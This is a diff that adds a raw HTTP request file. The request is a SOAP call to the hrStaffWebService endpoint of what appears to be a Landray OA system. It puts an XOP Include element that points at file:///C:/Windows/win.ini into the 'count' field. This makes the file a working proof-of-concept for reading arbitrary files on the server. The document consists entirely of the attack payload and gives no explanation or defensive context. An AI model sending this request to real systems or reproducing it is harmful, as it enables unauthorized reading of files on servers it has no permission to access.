@@ -1,0 +1,23 @@
+POST /sys/webservice/hrStaffWebService HTTP/1.1
+Host: 
+User-Agent: Mozilla/5.0 (Windows NT 5.1) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/35.0.3319.102 Safari/537.36
+Connection: close
+Content-Type: multipart/related; boundary=----4upt9dwdca8rtwq9osuz
+SOAPAction: ""
+Accept-Encoding: gzip, deflate
+ 
+------4upt9dwdca8rtwq9osuz
+Content-Disposition: form-data; name="a"
+ 
+<soapenv:Envelope xmlns:soapenv="http://schemas.xmlsoap.org/soap/envelope/" xmlns:web="http://webservice.staff.hr.kmss.landray.com/">
+<soapenv:Header/>
+<soapenv:Body>
+    <web:getHrStaffElements>
+        <arg0>
+            <beginTimeStamp>a</beginTimeStamp>
+            <count><xop:Include xmlns:xop="http://www.w3.org/2004/08/xop/include" href="file:///C:/Windows/win.ini"/></count>
+        </arg0>
+    </web:getHrStaffElements>
+</soapenv:Body>
+</soapenv:Envelope>
+------4upt9dwdca8rtwq9osuz--
